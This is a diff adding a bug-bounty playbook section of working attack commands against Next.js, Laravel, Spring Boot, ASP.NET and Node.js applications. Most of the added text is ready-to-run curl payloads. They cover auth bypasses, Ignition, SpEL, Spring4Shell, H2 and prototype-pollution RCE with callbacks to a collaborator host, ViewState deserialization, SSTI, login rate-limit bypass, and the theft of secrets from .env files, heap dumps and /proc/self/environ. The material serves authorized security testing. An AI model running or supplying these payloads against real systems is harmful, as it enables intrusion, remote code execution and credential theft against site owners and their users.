@@ -194,3 +194,329 @@ Tools: `kiterunner` natively eats OpenAPI; `sj` (Swagger Jacker), `apidetector`,
 - **`hunt-subdomain`** — CORS regex with wildcard subdomain trusts a takeoverable host. Chain primitive: CORS allowlist `*.target.com` + subdomain takeover → attacker-controlled origin reads credentialed API responses.
 - **`security-arsenal`** — Load the JWT Attack Payloads section (alg=none, kid path traversal, JWK injection, embedded JWK) and the Mass-Assignment Field Wordlist (`is_admin`, `role`, `verified`, `permissions`, `org_id`, `tenant_id`).
 - **`triage-validation`** — Apply the Server-Policy-vs-State gate: a permissive CORS header alone is informational; demonstrate actual cross-origin credentialed read of sensitive data before reporting.
+
+---
+
+## Field techniques (bb context)
+
+> Sources: recon-skills (MIT) — hunt-nextjs, hunt-laravel, hunt-springboot, hunt-aspnet, hunt-nodejs.
+
+### Next.js
+
+**Fingerprint**
+```bash
+# Build ID + version
+curl -s https://$TARGET/ | grep -oP '"buildId":"[^"]+"'
+curl -sI https://$TARGET/ | grep -i "x-powered-by\|x-nextjs"
+BUILD_ID=$(curl -s https://$TARGET/ | grep -oP '"buildId":"\K[^"]+')
+
+# Source map exposure — if .map files return 200 + JSON, server-side code is exposed
+curl -s "https://$TARGET/_next/static/chunks/pages/index.js.map" | head -3
+curl -s "https://$TARGET/_next/static/chunks/main.js.map" | head -3
+```
+
+**Server Actions auth bypass** (Next.js 14+)
+```bash
+# Extract action IDs from HTML / JS bundles
+curl -s https://$TARGET/ | grep -oP '"action":"[a-f0-9]+"'
+grep -r "createActionURL\|\$\$ACTION_" recon/$TARGET/ --include="*.js" 2>/dev/null
+
+# Call Server Action directly without auth (Next-Action header carries action ID)
+curl -s -X POST https://$TARGET/target-page \
+  -H "Next-Action: ACTION_ID_HERE" \
+  -H "Content-Type: multipart/form-data; boundary=----" \
+  -H "Cookie: " \
+  --data-raw $'------\r\nContent-Disposition: form-data; name="1"\r\n\r\n[]\r\n------\r\n'
+# Confirmed if action executes / returns data with no valid session
+```
+
+**Middleware auth bypass** — middleware often skips `/_next/static` and `/_next/data` paths
+```bash
+# Protected route direct
+curl -s -o /dev/null -w "%{http_code}" https://$TARGET/admin/dashboard
+
+# SSG/ISR JSON — middleware matcher may not apply
+curl -s "https://$TARGET/_next/data/$BUILD_ID/admin/dashboard.json"
+
+# Encoded path traversal
+curl -s "https://$TARGET/%5Fnext/data/$BUILD_ID/admin/users.json"
+curl -s "https://$TARGET/_next/data/$BUILD_ID/..%2Fadmin%2Fusers.json"
+```
+
+**`/_next/image` SSRF** (CVE-2024-34351 — Server Actions SSRF via Host header, fixed 14.1.1; `/_next/image` is a separate allowlist-gated path)
+```bash
+# OOB-only confirmation — 200 + optimized image body is NOT proof alone
+COLLAB="http://UNIQUE.COLLAB_HOST"
+curl -s "https://$TARGET/_next/image?url=$COLLAB/nextjs-ssrf&w=64&q=75"
+curl -s "https://$TARGET/_next/image?url=http://169.254.169.254/latest/meta-data/&w=64&q=75"
+# Confirm via Interactsh/Collaborator callback; status code alone is never sufficient
+```
+
+**ISR cache poisoning** — user input reaching cached page content
+```bash
+MARK="zqx$(date +%s)"
+# 1) Inject marker into query param that influences page content
+curl -s "https://$TARGET/blog/post?preview=<b>$MARK</b>" -o /dev/null
+# 2) Fetch clean URL from a fresh client — if marker persists it's cached
+curl -si "https://$TARGET/blog/post" | grep -iE "$MARK|x-nextjs-cache|age:"
+# On-demand revalidation endpoint (secret guess)
+curl -s "https://$TARGET/api/revalidate?secret=secret&path=/blog/post"
+```
+
+**RSC payload + env leakage** — `__NEXT_DATA__` in HTML may contain server-side props not intended for clients
+```bash
+curl -s https://$TARGET/ | python3 -c "import sys,json,re; d=re.search(r'__NEXT_DATA__\s*=\s*(\{.+?\})</script',sys.stdin.read(),re.S); print(json.dumps(json.loads(d.group(1)),indent=2)[:2000]) if d else print('no __NEXT_DATA__')"
+# Debug stack frame endpoint (development builds left in production)
+curl -s "https://$TARGET/__nextjs_original-stack-frame?isServer=true&errorMessage=&file=pages%2Findex.js&methodName=&lineNumber=1&column=1"
+```
+
+**Severity guide:** Server Action auth bypass (data mutation) → High/Critical; `/_next/image` SSRF → cloud metadata = Critical; middleware bypass → admin panel = High; source map only = Low-Medium.
+
+---
+
+### Laravel
+
+**Fingerprint**
+```bash
+curl -sI https://$TARGET/ | grep -i "x-powered-by\|laravel_session\|laravel_token"
+curl -s "https://$TARGET/" | grep -i "laravel\|csrf_token\|_token"
+curl -s "https://$TARGET/storage/" -o /dev/null -w "%{http_code}"  # 403 = storage/ exists
+```
+
+**Debug mode + Ignition RCE (CVE-2021-3129)** — Laravel < 8.4.2 + `APP_DEBUG=true`
+```bash
+# Check if debug mode is ON (stack trace on any error)
+curl -s "https://$TARGET/nonexistent-route-xyz" | grep -i "app_debug\|laravel\|ignition"
+
+# Ignition execute-solution RCE (no auth required on vulnerable versions)
+curl -s -X POST "https://$TARGET/_ignition/execute-solution" \
+  -H "Content-Type: application/json" \
+  -d '{"solution": "Facade\\Ignition\\Solutions\\MakeViewVariableOptionalSolution",
+       "parameters": {"variableName": "x", "viewFile": "php://filter/write=convert.base64-decode/resource=/var/www/html/public/shell.php"},
+       "exceptionClass": "ErrorException", "exceptionMessage": "test"}'
+# Full PoC: https://github.com/ambionics/laravel-exploits
+```
+
+**Telescope + Horizon** — admin dashboards sometimes left open
+```bash
+curl -s "https://$TARGET/telescope" | grep -i "laravel telescope\|requests\|queries"
+curl -s "https://$TARGET/telescope/api/requests" | python3 -m json.tool | head -50
+curl -s "https://$TARGET/horizon" | grep -i "laravel horizon\|jobs\|queues"
+# Telescope: full req/resp logs, DB queries, Redis cmds, env vars, scheduled jobs
+# Horizon: queue job payloads (may contain API keys, PII, credentials)
+```
+
+**`.env` + `APP_KEY` exposure → ATO**
+```bash
+curl -s "https://$TARGET/.env" | grep -i "app_key\|db_password\|mail_password\|aws"
+# If APP_KEY leaked: forge encrypted Laravel session cookie → ATO
+# Tool: php-laravel-cookie-forge or laravel-cookie-decrypt
+```
+
+**Signed URL bypass** — `URL::signedRoute` validates signature but may skip extra params
+```bash
+# Get a legitimate signed URL (e.g., email unsubscribe link)
+# Test: add extra params — does signature still validate?
+curl -s "https://$TARGET/unsubscribe?user=VICTIM_ID&signature=VALID_SIG&extra_param=injected"
+```
+
+**Cookie deserialization** — if `APP_KEY` is known, forge malicious serialized PHP object
+```bash
+# Requires APP_KEY; use phpggc gadget chains
+phpggc Laravel/RCE6 system id | php -r 'echo base64_encode(file_get_contents("php://stdin"));'
+# Then encrypt with APP_KEY and set as laravel_session cookie
+```
+
+**Chain:** Debug mode ON → CVE-2021-3129 = Critical RCE; `.env` + `APP_KEY` → cookie forge → Critical ATO; Telescope/Horizon open → High credential theft.
+
+---
+
+### Spring Boot
+
+**Fingerprint**
+```bash
+curl -sI https://$TARGET/ | grep -i "x-application-context\|whitelabel"
+curl -s "https://$TARGET/nonexistent" | grep -i "whitelabel error page\|spring"
+curl -s "https://$TARGET/actuator" | python3 -m json.tool 2>/dev/null | grep -i "links\|_links"
+```
+
+**Actuator endpoint enumeration** — require JSON Content-Type, not just HTTP 200
+```bash
+BASE="https://$TARGET/actuator"
+for EP in env heapdump threaddump mappings beans metrics loggers info health \
+          configprops shutdown trace httptrace auditevents sessions scheduledtasks \
+          caches flyway liquibase refresh restart; do
+  BODY=$(curl -s -H "Accept: application/json" "$BASE/$EP")
+  CT=$(curl -s -o /dev/null -w "%{content_type}" -H "Accept: application/json" "$BASE/$EP")
+  if echo "$CT" | grep -qi "json" && ! echo "$BODY" | grep -qi "Whitelabel Error Page\|<html"; then
+    echo "[+] EXPOSED: $BASE/$EP"
+  fi
+done
+
+# Get secrets from /env
+curl -s "$BASE/env" | python3 -m json.tool 2>/dev/null | grep -i "password\|secret\|key\|token" | head -20
+
+# Get full API surface from /mappings
+curl -s "$BASE/mappings" | python3 -m json.tool 2>/dev/null | grep -oP '"pattern":"\K[^"]+' | sort
+```
+
+**Heap dump analysis** — download and grep for secrets (can be 100MB+)
+```bash
+curl -s "$BASE/heapdump" -o /tmp/heapdump.hprof
+strings /tmp/heapdump.hprof | grep -iE "(password|secret|api.?key|token|bearer|private.?key)" | sort -u | head -50
+strings /tmp/heapdump.hprof | grep -oP "AKIA[A-Z0-9]{16}" | sort -u   # AWS keys
+strings /tmp/heapdump.hprof | grep -oP "sk_live_[A-Za-z0-9]+" | sort -u  # Stripe keys
+strings /tmp/heapdump.hprof | grep -oP "Bearer [A-Za-z0-9._-]+" | sort -u
+```
+
+**H2 Console RCE** — in-memory DB admin UI exposed
+```bash
+curl -s "https://$TARGET/h2-console" | grep -i "h2 console\|login"
+# If accessible: CREATE ALIAS cmd AS $$ String cmd(String x) throws Exception { Runtime.getRuntime().exec(x); return ""; }$$; CALL cmd('curl COLLAB_HOST/h2rce');
+```
+
+**SpEL injection** — Spring Expression Language in user-controlled fields
+```bash
+# Probe: #{7*7} should reflect 49
+curl -s -X POST "https://$TARGET/api/user/name" -H "Content-Type: application/json" -d '{"name": "#{7*7}"}'
+
+# RCE via OOB (exec() returns Process, not String — use curl callback):
+curl -s -X POST "https://$TARGET/api/user/name" -H "Content-Type: application/json" \
+  -d '{"name": "#{T(java.lang.Runtime).getRuntime().exec(new String[]{\"sh\",\"-c\",\"curl COLLAB_HOST/spel-$(id|base64)\"})}"}'
+
+# CVE-2022-22963 — Spring Cloud Function SpEL via routing header
+curl -s -X POST "https://$TARGET/functionRouter" \
+  -H "spring.cloud.function.routing-expression: T(java.lang.Runtime).getRuntime().exec(\"curl COLLAB_HOST/spel-rce\")" \
+  -d "test"
+```
+
+**Spring4Shell (CVE-2022-22965)** — Spring Framework < 5.3.18 + Tomcat → RCE via data binding
+```bash
+# Check version via /actuator/info or error banner
+# PoC: POST to any Spring MVC endpoint with class.module.classLoader.URLs[0]=jar:http://COLLAB_HOST/
+curl -s -X POST "https://$TARGET/any-mvc-endpoint" \
+  --data "class.module.classLoader.URLs[0]=jar:http://COLLAB_HOST/malicious.jar!/"
+# Full PoC: https://github.com/BobTheShoplifter/Spring4Shell-POC
+```
+
+**Jolokia JMX exposure** — remote code via MBean
+```bash
+curl -s "https://$TARGET/actuator/jolokia/list" | python3 -m json.tool | grep -i "exec\|invoke\|mlet"
+# MLet MBean → load remote JAR → RCE
+curl -s "https://$TARGET/actuator/jolokia/exec/com.sun.management:type=DiagnosticCommand/vmLog/arguments=!%7B!%22arguments!%22:!%5B!%22-Xlog:all=trace:file=/tmp/test.log!%22!%5D!%7D"
+```
+
+---
+
+### ASP.NET
+
+**Fingerprint + surface enumeration**
+```bash
+curl -sI https://$TARGET/ | grep -i "x-aspnet-version\|x-aspnetmvc-version\|x-powered-by: asp"
+# Trigger version banner
+curl -s -X POST "https://$TARGET/page.aspx" --data "__VIEWSTATE=AAAA"
+# Probe diagnostic/log endpoints
+for EP in trace.axd elmah.axd elmah.axd/?id=0 Elmah.axd ScriptResource.axd WebResource.axd; do
+  CODE=$(curl -s -o /dev/null -w "%{http_code}" "https://$TARGET/$EP")
+  [[ "$CODE" == "200" ]] && echo "[+] $EP → $CODE"
+done
+# WCF service discovery
+curl -s "https://$TARGET/" | grep -oP 'href="[^"]+\.svc[^"]*"' | sort -u
+```
+
+**ViewState deserialization** — signed-only = exploitable with machineKey
+```bash
+# Locate __VIEWSTATE forms
+curl -s "https://$TARGET/page.aspx" | grep -oP 'name="__VIEWSTATE[^"]*" value="[^"]+"'
+
+# Check if encrypted: __VIEWSTATEENCRYPTED value="" = signed-only (exploitable)
+curl -s "https://$TARGET/page.aspx" | grep "__VIEWSTATEENCRYPTED"
+
+# Dual-parser differential (proves two deserialization paths):
+# Send XML-shaped ViewState — different error than garbage = dual-parser confirmed
+curl -s -X POST "https://$TARGET/page.aspx" \
+  --data "__VIEWSTATE=%3Cxss%2F%3E&__VIEWSTATEGENERATOR=DEADBEEF" | grep -i "corrupted\|invalid\|mac failed"
+```
+
+**machineKey recovery sources** (enables ViewState forge + cookie decrypt)
+```bash
+# ELMAH error log — may contain web.config fragments
+curl -s "https://$TARGET/elmah.axd" | grep -i "machinekey\|validationkey\|decryptionkey"
+# Public GitHub / source leak search:
+# github.com search: "validationKey" "decryptionKey" site:target.com
+# Once recovered: ysoserial.net TypeConfuseDelegate gadget → RCE
+# ysoserial.exe -p ViewState -g TypeConfuseDelegate -c "cmd /c curl COLLAB_HOST/rce" --validationalg="SHA1" --validationkey="KEY" --generator="PAGE_GENERATOR" --viewstateuserkey="" --isdebug
+```
+
+**Telerik RadAsyncUpload RCE**
+```bash
+# Detect endpoint
+curl -s "https://$TARGET/Telerik.Web.UI.WebResource.axd?type=rau" | grep -i "telerik\|raupostback"
+# CVE-2017-11317 / CVE-2019-18935: exposed handler + known/guessable key → file write → RCE
+# Tool: https://github.com/bao7uo/dp_crypto (key recovery) + ysoserial.net Telerik gadget
+```
+
+**Detection signatures:** `__VIEWSTATE`, `__VIEWSTATEGENERATOR`, `__VIEWSTATEENCRYPTED` (empty = signed-only), `ASP.NET_SessionId`, `.ASPXAUTH`, `Server: Microsoft-IIS`, `X-AspNet-Version`.
+
+---
+
+### Node.js
+
+**Fingerprint**
+```bash
+curl -sI https://$TARGET/ | grep -i "x-powered-by: express\|x-powered-by: node"
+curl -s "https://$TARGET/package.json"          # dependency list + versions
+curl -s "https://$TARGET/package-lock.json"
+curl -s "https://$TARGET/nonexistent-xyz" | grep -i "cannot GET\|express\|node"
+```
+
+**Prototype Pollution → RCE chains** (new vs generic `__proto__` coverage above — specific Node.js sinks)
+```bash
+# Sink 1: options.shell pollution (child_process)
+curl -s -X POST https://$TARGET/api/update -H "Content-Type: application/json" \
+  -d '{"__proto__": {"shell": "node", "NODE_OPTIONS": "--require /proc/self/fd/0"}}'
+
+# Sink 2: lodash template sourceURL pollution (CVE-2021-23337)
+curl -s -X POST https://$TARGET/api/render -H "Content-Type: application/json" \
+  -d '{"__proto__": {"sourceURL": "\nreturn process.mainModule.require(\"child_process\").execSync(\"curl COLLAB_HOST/pp-rce\").toString()//"}}'
+
+# Sink 3: EJS outputFunctionName pollution
+curl -s -X POST https://$TARGET/api/template -H "Content-Type: application/json" \
+  -d '{"__proto__": {"outputFunctionName": "x;process.mainModule.require(\"child_process\").execSync(\"curl COLLAB_HOST/ejs-pp\");x"}}'
+
+# Confirm via Interactsh OOB callback — no reflection needed
+```
+
+**Express trust proxy — IP allowlist / rate-limit bypass**
+```bash
+# Spoof localhost to reach admin endpoints
+curl -s -X POST https://$TARGET/api/admin/action \
+  -H "X-Forwarded-For: 127.0.0.1" -H "Content-Type: application/json" -d '{"action": "test"}'
+# Rate-limit bypass via rotating fake IPs
+for i in $(seq 1 50); do
+  curl -s https://$TARGET/api/login -H "X-Forwarded-For: 1.2.3.$i" \
+    -d '{"email":"admin@test.com","password":"wrong"}' -o /dev/null -w "$i: %{http_code}\n"
+done
+```
+
+**Template engine SSTI** — EJS / Pug / Handlebars
+```bash
+# EJS: probe with arithmetic
+curl -s -X POST https://$TARGET/api/render -H "Content-Type: application/json" \
+  -d '{"template": "<%= 7*7 %>"}'   # → 49 confirms SSTI
+# EJS RCE
+curl -s -X POST https://$TARGET/api/render -H "Content-Type: application/json" \
+  -d '{"template": "<%= process.mainModule.require(\"child_process\").execSync(\"id\").toString() %>"}'
+
+# Pug RCE
+curl -s -X POST https://$TARGET/api/render -H "Content-Type: application/json" \
+  -d '{"template": "- var x = root.process\n= x.mainModule.require(\"child_process\").execSync(\"id\")"}'
+```
+
+**`/proc/self/environ` exfil** (via LFI on Node.js file-serving routes)
+```bash
+curl -s "https://$TARGET/api/file?path=/proc/self/environ" | tr '\0' '\n' | grep -iE "aws|secret|key|token|password"
+# Also try: /proc/self/cmdline, /proc/self/fd/0
+```
+
+**Chain:** Prototype pollution + EJS/lodash sink → Critical RCE; Express trust proxy → auth bypass + rate-limit bypass; SSTI → Critical RCE; `/proc/self/environ` LFI → cloud credential theft.
